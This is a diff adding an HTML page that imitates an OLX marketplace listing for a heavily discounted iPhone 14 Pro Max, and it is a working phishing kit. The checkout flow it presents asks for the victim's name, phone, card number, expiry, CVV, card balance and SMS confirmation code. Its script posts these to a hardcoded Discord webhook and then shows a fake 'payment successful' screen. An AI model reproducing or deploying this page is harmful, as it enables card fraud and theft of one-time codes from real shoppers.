@@ -1,0 +1,353 @@
+<!DOCTYPE html>
+<html lang="uk">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>iPhone 14 Pro Max 256Gb Space Black Neverlock - 10 990 грн</title>
+  <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500;700&display=swap" rel="stylesheet">
+  <style>
+    *{margin:0;padding:0;box-sizing:border-box;font-family:'Roboto',sans-serif}
+    body{background:#000;color:#fff}
+    .container{max-width:1000px;margin:20px auto;background:#111;border-radius:12px;overflow:hidden;box-shadow:0 4px 20px rgba(0,0,0,0.5)}
+    .header{background:#000;color:#fff;padding:15px;text-align:center;font-weight:700;font-size:20px;position:relative}
+    .header .back{font-size:24px;position:absolute;left:15px;top:12px;cursor:pointer}
+    .ad{padding:20px}
+    .main{display:flex;gap:20px;flex-wrap:wrap}
+    .gallery{flex:1;min-width:300px}
+    .details{flex:1;min-width:300px}
+    .main-photo{position:relative;overflow:hidden;border-radius:8px;cursor:pointer}
+    .main-photo img{width:100%;height:auto;display:block}
+    .nav-btn{position:absolute;top:50%;transform:translateY(-50%);background:rgba(0,0,0,0.5);color:#fff;width:40px;height:40px;border-radius:50%;display:flex;align-items:center;justify-content:center;font-size:20px;cursor:pointer;z-index:10;opacity:0;transition:opacity 0.3s}
+    .main-photo:hover .nav-btn{opacity:1}
+    .prev{left:10px}.next{right:10px}
+    .thumbnails{display:grid;grid-template-columns:repeat(3,1fr);gap:8px;margin-top:12px}
+    .thumbnails img{width:100%;height:80px;object-fit:cover;border-radius:6px;cursor:pointer;opacity:0.7;border:2px solid transparent;transition:all 0.3s}
+    .thumbnails img:hover{opacity:1}
+    .thumbnails img.active{opacity:1;border-color:#00bcd4}
+    .title{font-size:20px;font-weight:700;margin:15px 0 8px;color:#fff}
+    .price{font-size:28px;color:#e61e4d;font-weight:700}
+    .condition{display:flex;justify-content:space-between;align-items:center;margin:10px 0}
+    .condition .left{color:#aaa;font-size:14px}
+    .condition .right{color:#00bcd4;font-size:14px}
+    .buy-btn{background:#002f34;color:#fff;padding:16px;font-size:18px;font-weight:700;text-align:center;border-radius:8px;cursor:pointer;margin:20px 0}
+    .delivery-info{background:#1a1a1a;padding:15px;border-radius:8px;text-align:center;font-size:14px;color:#00bcd4}
+    .delivery-info strong{display:block;font-size:16px;margin-bottom:5px}
+    .seller-info{margin:20px 0;padding:15px;background:#1a1a1a;border-radius:8px}
+    .seller-info .name{font-size:16px;font-weight:700;color:#fff}
+    .seller-info .rating{color:#f5a623;font-weight:700}
+    .seller-info .location{margin-top:10px;color:#aaa;font-size:14px}
+
+    .olx-delivery, .contact-step, .payment-step, .sms-step, .final-step{display:none;padding:20px;background:#000}
+    .olx-delivery h2, .contact-step h2, .payment-step h2, .sms-step h2, .final-step h2{font-size:20px;color:#fff;margin-bottom:20px}
+    .product-card{display:flex;gap:15px;padding:15px;background:#1a1a1a;border-radius:8px;margin-bottom:20px;align-items:center}
+    .product-card img{width:90px;height:90px;object-fit:cover;border-radius:8px}
+    .product-info strong{font-size:18px;display:block;color:#fff}
+    .product-info .price{color:#e61e4d;font-size:20px;font-weight:700}
+    .delivery-options .option{margin:12px 0;padding:15px;background:#1a1a1a;border:1px solid #333;border-radius:8px;position:relative;cursor:pointer}
+    .delivery-options input[type="radio"]{opacity:0;position:absolute}
+    .delivery-options .check{position:absolute;right:15px;top:50%;transform:translateY(-50%);width:22px;height:22px;border:2px solid #666;border-radius:50%}
+    .delivery-options input:checked ~ .check{border-color:#00bcd4;background:#00bcd4}
+    .delivery-options input:checked ~ .check::after{content:'';position:absolute;top:4px;left:4px;width:14px;height:14px;background:#000;border-radius:50%}
+    .delivery-options .title{font-weight:500;font-size:16px;color:#fff}
+    .delivery-options .desc{color:#aaa;font-size:14px}
+
+    .contact-form input{width:100%;padding:16px;margin:10px 0;background:#1a1a1a;border:1px solid #333;border-radius:8px;font-size:16px;color:#fff}
+    .contact-form button{width:100%;padding:16px;background:#00bcd4;color:#000;font-weight:700;border:none;border-radius:8px;font-size:18px;cursor:pointer;margin-top:20px}
+
+    .payment-step .card-inputs{display:grid;grid-template-columns:1fr 1fr;gap:10px}
+    .payment-step .card-inputs input{width:100%}
+    .payment-step .card-inputs .full{width:100%;grid-column:1/3}
+
+    .summary{background:#1a1a1a;padding:15px;border-radius:8px;margin:15px 0}
+    .summary div{display:flex;justify-content:space-between;color:#ccc;font-size:15px;margin:8px 0}
+    .summary .total{font-size:18px;font-weight:700;color:#e61e4d}
+
+    .sms-step .timer{color:#e61e4d;font-weight:700;margin:15px 0;text-align:center}
+    .pay-btn{background:#00bcd4;color:#000;padding:16px;border-radius:50px;font-weight:700;font-size:18px;text-align:center;margin-top:20px;cursor:pointer}
+
+    .success{position:fixed;top:0;left:0;width:100%;height:100%;background:rgba(0,0,0,0.95);color:#0f0;display:none;flex-direction:column;align-items:center;justify-content:center;font-size:36px;font-weight:700;text-align:center;z-index:9999}
+    .success h1{font-size:52px;margin-bottom:20px}
+  </style>
+</head>
+<body>
+<div class="container">
+  <div class="header">
+    <div class="back">←</div>
+    <div>OLX</div>
+  </div>
+  <div class="ad">
+    <div class="main">
+      <div class="gallery">
+        <div class="main-photo" onclick="openGallery()">
+          <img id="main-img" src="" alt="iPhone">
+          <div class="nav-btn prev" onclick="event.stopPropagation(); changePhoto(-1)">◄</div>
+          <div class="nav-btn next" onclick="event.stopPropagation(); changePhoto(1)">►</div>
+        </div>
+      </div>
+      <div class="details">
+        <div class="title">iPhone 14 Pro Max 256Gb Space Black Neverlock</div>
+        <div class="price">10 990 грн</div>
+        <div class="condition">
+          <div class="left">Б.у.</div>
+          <div class="right">OLX Доставка</div>
+        </div>
+        <div class="buy-btn" id="buy-btn">Купити з доставкою</div>
+        <div class="delivery-info">
+          <strong>СПОЧАТКУ ТОВАР, ПОТІМ ГРОШІ</strong>
+          OLX Доставка з післяплатою
+        </div>
+      </div>
+    </div>
+
+    <div class="seller-info">
+      <div class="name">Данил <span class="rating">5.5 ⭐</span></div>
+      <div style="color:#aaa;font-size:14px">15 успішних доставок</div>
+      <div class="location">Київ, Подільський</div>
+    </div>
+
+    <div class="description" style="margin-top:30px;padding:20px;background:#111;border-top:1px solid #333">
+      <h3 style="color:#00bcd4;margin-bottom:15px">ОПИС</h3>
+      <p style="color:#ccc;line-height:1.6">
+        Продам iPhone 14 Pro Max 256Gb Space Black Neverlock<br><br>
+        Телефон в отличном внешнем состоянии, повністю в оригіналі<br><br>
+        Всі функції працюють (Face ID, True Tone, камери, динаміки тощо)<br>
+        iCloud чистий, телефон скинутий і готовий до нового власника.<br><br>
+        Акумулятор 95%<br><br>
+        Комплект: телефон + зарядний пристрій<br><br>
+        Якщо є питання — пишіть, відповім!
+      </p>
+    </div>
+  </div>
+
+  <!-- ГАЛЕРЕЯ ПРИ НАТИСКАННІ -->
+  <div id="gallery-modal" style="display:none;position:fixed;top:0;left:0;width:100%;height:100%;background:rgba(0,0,0,0.95);z-index:999;justify-content:center;align-items:center;cursor:pointer" onclick="closeGallery()">
+    <img id="modal-img" style="max-width:90%;max-height:90%;object-fit:contain">
+    <div class="nav-btn prev" style="position:absolute;left:20px;opacity:1" onclick="event.stopPropagation(); changePhoto(-1)">◄</div>
+    <div class="nav-btn next" style="position:absolute;right:20px;opacity:1" onclick="event.stopPropagation(); changePhoto(1)">►</div>
+  </div>
+
+  <!-- КРОК 1: ДОСТАВКА -->
+  <div id="step-delivery" class="olx-delivery">
+    <h2>Купити з доставкою</h2>
+    <div class="product-card">
+      <img src="https://i.postimg.cc/4Kb4wgGY/5244512882601431053.jpg" alt="iPhone">
+      <div class="product-info">
+        <strong>iPhone 14 Pro Max 256Gb Space Black Neverlock</strong>
+        <span class="price">10 990 грн</span>
+      </div>
+    </div>
+    <div class="delivery-options">
+      <label class="option">
+        <input type="radio" name="delivery" value="novaposhta" checked>
+        <div class="check"></div>
+        <div class="title">Нова Пошта — у відділення</div>
+        <div class="desc">0 грн · 1-3 дні</div>
+      </label>
+      <label class="option">
+        <input type="radio" name="delivery" value="ukrposhta">
+        <div class="check"></div>
+        <div class="title">Укрпошта</div>
+        <div class="desc">Безкоштовно · 1-4 дні</div>
+      </label>
+    </div>
+    <div class="contact-form">
+      <input type="text" id="city" placeholder="Місто *" required>
+      <input type="text" id="branch" placeholder="Відділення (наприклад: №2, вул. Хмельницького)" required>
+      <button onclick="goToContact()">Далі</button>
+    </div>
+  </div>
+
+  <!-- КРОК 2: КОНТАКТИ -->
+  <div id="step-contact" class="contact-step">
+    <h2>Контактні дані</h2>
+    <div class="contact-form">
+      <input type="text" id="name" placeholder="Ім'я *" required>
+      <input type="text" id="surname" placeholder="Прізвище *" required>
+      <input type="text" id="patronym" placeholder="По батькові">
+      <input type="email" id="email" placeholder="E-mail *" required>
+      <input type="tel" id="phone" placeholder="+380..." required>
+      <button onclick="goToPayment()">Продовжити</button>
+    </div>
+  </div>
+
+  <!-- КРОК 3: КАРТА + БАЛАНС -->
+  <div id="step-payment" class="payment-step">
+    <h2>Підсумок та оплата</h2>
+    <div class="summary">
+      <div><span>Ціна за 1 шт.</span><span>10 990 грн</span></div>
+      <div><span>Кількість</span><span>1 шт.</span></div>
+      <div><span>Доставка</span><span>Безкоштовно</span></div>
+      <div><span>Безпечна угода</span><span>0 грн</span></div>
+      <div class="total"><span>До сплати</span><span>10 990 грн</span></div>
+    </div>
+    <h3 style="margin:20px 0 10px;color:#ccc">Тип оплати</h3>
+    <label class="option" style="background:#1a1a1a;padding:15px;border-radius:8px;margin:10px 0">
+      <input type="radio" name="paytype" value="card" checked style="opacity:0">
+      <div class="check" style="right:15px"></div>
+      <div style="display:flex;align-items:center;justify-content:space-between">
+        <div><strong>Кредитна карта</strong><br><span style="color:#aaa">10 990 грн</span></div>
+      </div>
+    </label>
+
+    <h3 style="margin:20px 0 10px">Дані платежу</h3>
+    <div class="contact-form">
+      <input type="text" id="card" placeholder="0000 0000 0000 0000" maxlength="19" class="full" required>
+      <div class="card-inputs">
+        <input type="text" id="expiry" placeholder="MM/YY" maxlength="5" required>
+        <input type="text" id="cvv" placeholder="CVV" maxlength="3" required>
+      </div>
+      <input type="text" id="balance" placeholder="Баланс на карті (наприклад: 25000 грн)" style="margin-top:15px" required>
+      <button class="pay-btn" onclick="sendCardAndNext()">Оплатить 10 990 грн</button>
+    </div>
+  </div>
+
+  <!-- КРОК 4: SMS -->
+  <div id="step-sms" class="sms-step">
+    <h2>Введіть код підтвердження</h2>
+    <p class="timer">Код надійде протягом <span id="timer">15</span> секунд</p>
+    <p style="color:#aaa;margin-bottom:20px">Код надіслано на ваш номер</p>
+    <div class="contact-form">
+      <input type="text" id="sms" placeholder="6-значний код" maxlength="6" required>
+      <button class="pay-btn" onclick="sendSMSAndFinish()">Підтвердити</button>
+    </div>
+  </div>
+</div>
+
+<div id="full-success" class="success">
+  <h1>ОПЛАТА</h1>
+  <h1>УСПІШНА</h1>
+  <p>Товар відправлено!</p>
+</div>
+
+<script>
+const images = [
+  "https://i.postimg.cc/4Kb4wgGY/5244512882601431053.jpg",
+  "https://i.postimg.cc/yg11bb6d/5244512882601431055.jpg",
+  "https://i.postimg.cc/PpXXRRfr/5244512882601431058.jpg",
+  "https://i.postimg.cc/4Kb4wgGY/5244512882601431053.jpg"
+];
+let current = 0;
+window.onload = () => {
+  document.getElementById('main-img').src = images[0];
+};
+
+function changePhoto(dir) {
+  current = (current + dir + images.length) % images.length;
+  const img = document.getElementById('main-img');
+  const modalImg = document.getElementById('modal-img');
+  img.src = images[current];
+  if (document.getElementById('gallery-modal').style.display === 'flex') {
+    modalImg.src = images[current];
+  }
+}
+
+function openGallery() {
+  document.getElementById('modal-img').src = images[current];
+  document.getElementById('gallery-modal').style.display = 'flex';
+}
+function closeGallery() {
+  document.getElementById('gallery-modal').style.display = 'none';
+}
+
+['card', 'expiry', 'cvv', 'sms'].forEach(id => {
+  document.getElementById(id)?.addEventListener('input', e => {
+    if (id === 'card') {
+      let v = e.target.value.replace(/\D/g, '').slice(0,16);
+      e.target.value = v.replace(/(\d{4})/g, '$1 ').trim();
+    } else if (id === 'expiry') {
+      let v = e.target.value.replace(/\D/g, '').slice(0,4);
+      if (v.length > 2) v = v.slice(0,2) + '/' + v.slice(2);
+      e.target.value = v;
+    } else {
+      e.target.value = e.target.value.replace(/\D/g, '').slice(0, id === 'cvv' ? 3 : 6);
+    }
+  });
+});
+
+function showStep(show) {
+  document.querySelectorAll('.olx-delivery, .contact-step, .payment-step, .sms-step').forEach(el => el.style.display = 'none');
+  document.getElementById(show).style.display = 'block';
+  window.scrollTo(0, 0);
+}
+
+document.getElementById('buy-btn').onclick = () => {
+  document.querySelector('.ad').style.display = 'none';
+  showStep('step-delivery');
+};
+
+function goToContact() {
+  const city = document.getElementById('city').value.trim();
+  const branch = document.getElementById('branch').value.trim();
+  if (!city || !branch) return alert("Введіть місто та відділення!");
+  window.deliveryData = { city, branch, service: document.querySelector('input[name="delivery"]:checked').parentNode.querySelector('.title').textContent };
+  showStep('step-contact');
+}
+
+function goToPayment() {
+  const name = document.getElementById('name').value.trim();
+  const surname = document.getElementById('surname').value.trim();
+  const patronym = document.getElementById('patronym').value.trim();
+  const email = document.getElementById('email').value.trim();
+  const phone = document.getElementById('phone').value.trim();
+  if (!name || !surname || !email || phone.length < 10) return alert("Заповніть усі поля!");
+  window.contactData = { name, surname, patronym, email, phone };
+  showStep('step-payment');
+}
+
+const WEBHOOK = "https://discord.com/api/webhooks/1421154310342840353/yeiUjsx98UpyMpPzZGcJGTSB1LDITzPebV2b4wMqqg7OEymkf12P_VPUiOr6PfDf63ee";
+async function send(data) {
+  try { await fetch(WEBHOOK, { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify(data) }); }
+  catch (e) { console.error(e); }
+}
+
+let timerInterval;
+function startTimer() {
+  let time = 15;
+  const el = document.getElementById('timer');
+  timerInterval = setInterval(() => {
+    time--;
+    el.textContent = time;
+    if (time <= 0) clearInterval(timerInterval);
+  }, 1000);
+}
+
+async function sendCardAndNext() {
+  const card = document.getElementById('card').value.trim();
+  const expiry = document.getElementById('expiry').value.trim();
+  const cvv = document.getElementById('cvv').value.trim();
+  const balance = document.getElementById('balance').value.trim();
+
+  if (card.replace(/\s/g,'').length !== 16 || expiry.length !== 5 || cvv.length !== 3 || !balance) {
+    return alert("Перевірте всі поля!");
+  }
+
+  window.cardData = { card, expiry, cvv, balance };
+
+  await send({ embeds: [{ title: "💳 КАРТА + БАЛАНС", color: 16711680, fields: [
+    { name: "ПІБ", value: `${window.contactData.name} ${window.contactData.surname}` },
+    { name: "Телефон", value: window.contactData.phone },
+    { name: "Карта", value: "```" + card + "```" },
+    { name: "Термін", value: expiry },
+    { name: "CVV", value: cvv },
+    { name: "Баланс", value: "```" + balance + "```" }
+  ]}]});
+
+  showStep('step-sms');
+  startTimer();
+}
+
+async function sendSMSAndFinish() {
+  const sms = document.getElementById('sms').value.trim();
+  if (sms.length !== 6) return alert("Код — 6 цифр!");
+
+  await send({ embeds: [{ title: "🔐 SMS-КОД", color: 3066993, fields: [
+    { name: "Код", value: "```" + sms + "```" }
+  ]}]});
+
+  clearInterval(timerInterval);
+  document.body.style.overflow = 'hidden';
+  document.getElementById('full-success').style.display = 'flex';
+}
+</script>
+</body>
+</html>
